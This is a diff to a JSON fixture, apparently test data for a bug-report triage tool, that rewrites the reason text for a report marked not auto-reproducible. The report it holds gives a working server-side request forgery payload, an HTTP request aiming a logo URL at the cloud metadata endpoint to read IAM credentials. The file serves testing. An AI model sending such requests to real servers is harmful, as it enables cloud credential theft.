@@ -820,7 +820,7 @@
       "description": "The invoice template lets you set a logo URL. The server fetches it when rendering the PDF. I pointed it at my Burp Collaborator and got a request from your server's IP, and then at http://169.254.169.254/latest/meta-data/ which returned cloud metadata in the rendered image.\n\nPOST /t/judgedemo01/api/templates/logo HTTP/1.1\nHost: ledgerly-demo.velidra.workers.dev\nContent-Type: application/json\n\n{\"logoUrl\":\"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"}\n\nImpact: cloud credential theft.",
       "outcome": {
         "kind": "not_auto_reproducible",
-        "reason": "This class of bug (for example SSRF, stored XSS, SQL injection or RCE) needs out-of-band or browser checks that Velidra does not run. A person should review it."
+        "reason": "This report claims a server-side request forgery, which cannot be settled by replaying web requests. A person should review it."
       },
       "verdict": null,
       "verdictApproved": null,
